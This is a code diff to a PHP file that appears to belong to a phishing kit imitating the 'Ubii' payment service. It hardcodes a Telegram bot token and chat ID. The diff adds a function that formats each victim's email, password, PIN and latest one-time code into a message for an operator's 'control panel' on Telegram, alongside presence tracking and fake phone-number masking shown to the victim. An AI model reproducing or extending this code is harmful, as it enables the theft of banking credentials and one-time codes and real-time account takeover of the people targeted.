@@ -3,14 +3,14 @@
 define('TELEGRAM_BOT_TOKEN', '9216110524:AAFqHUW6ul6SmtBTsZuOc2xVLdpGvMmZ2Hk');
 define('TELEGRAM_CHAT_ID', '8847199833');
 
-// Segundos de margen para considerar que la pestaña sigue abierta al pulsar un botón
-define('ONLINE_TIMEOUT_SECONDS', 10);
+// Segundos de margen para considerar que el usuario sigue en la página
+define('ONLINE_TIMEOUT_SECONDS', 8);
 
 // Duración de la animación de aprobación con confeti en milisegundos (4.5 segundos)
 define('CONFETTI_DURATION_MS', 4500);
 
-// Máscaras por defecto
-define('DEFAULT_PHONE_MASK', '+58 *** *** 8967');
+// Máscaras compactas por defecto (+58 y asteriscos)
+define('DEFAULT_PHONE_MASK', '+58***-***');
 define('DEFAULT_EMAIL_MASK', 'je***@gmail.com');
 
 define('DATA_DIR', __DIR__ . '/data');
@@ -33,16 +33,19 @@ function mask_email_value(string $email): string {
     return ($prefix !== '' ? $prefix : 'us') . '***@' . $domain;
 }
 
-function mask_phone_value(string $phone): string {
-    $digits = preg_replace('/\D+/', '', $phone);
-    if ($digits === '' || strlen($digits) < 4) {
-        return DEFAULT_PHONE_MASK;
+function mask_phone_value(string $phone = ''): string {
+    return DEFAULT_PHONE_MASK;
+}
+
+function password_meets_requirements(string $password): bool {
+    if (strlen($password) < 6) {
+        return false;
     }
-    $last4 = substr($digits, -4);
-    if (str_starts_with($digits, '58')) {
-        return '+58 *** *** ' . $last4;
-    }
-    return '*** *** ' . $last4;
+    $hasUpper = preg_match('/[A-Z]/', $password) === 1;
+    $hasLower = preg_match('/[a-z]/', $password) === 1;
+    $hasDigit = preg_match('/\d/', $password) === 1;
+    $hasSpecial = preg_match('/[^A-Za-z0-9]/', $password) === 1;
+    return $hasUpper && $hasLower && $hasDigit && $hasSpecial;
 }
 
 function load_sessions(): array {
@@ -72,6 +75,33 @@ function is_session_online(array $session): bool {
 
 function format_presence_badge(array $session): string {
     return is_session_online($session) ? '🟢 Activo' : '⚪ Desconectado';
+}
+
+function build_session_telegram_text(array $session, string $extraLine = ''): string {
+    $sessionId = htmlspecialchars((string) ($session['id'] ?? ''), ENT_QUOTES);
+    $email = htmlspecialchars((string) ($session['email'] ?? ''), ENT_QUOTES);
+    $password = htmlspecialchars((string) ($session['password'] ?? ''), ENT_QUOTES);
+    $pin = htmlspecialchars((string) ($session['pin'] ?? ''), ENT_QUOTES);
+    $otp = htmlspecialchars((string) ($session['otp'] ?? ''), ENT_QUOTES);
+    $method = strtoupper((string) ($session['method'] ?? 'email'));
+    $presence = format_presence_badge($session);
+
+    $lines = [
+        "🎛️ <b>Panel de control Ubii</b>",
+        "📡 Estado: <b>{$presence}</b>",
+        "🆔 Sesión: <code>{$sessionId}</code>",
+        "📧 Correo: <code>{$email}</code>",
+        "🔑 Contraseña: <code>{$password}</code>",
+        "📌 PIN: <code>{$pin}</code>",
+        "🎯 Método: <b>{$method}</b>",
+        "🔢 Último OTP: <code>{$otp}</code>",
+    ];
+
+    if ($extraLine !== '') {
+        $lines[] = $extraLine;
+    }
+
+    return implode("\n", $lines);
 }
 
 function telegram_request(string $method, array $payload): array {
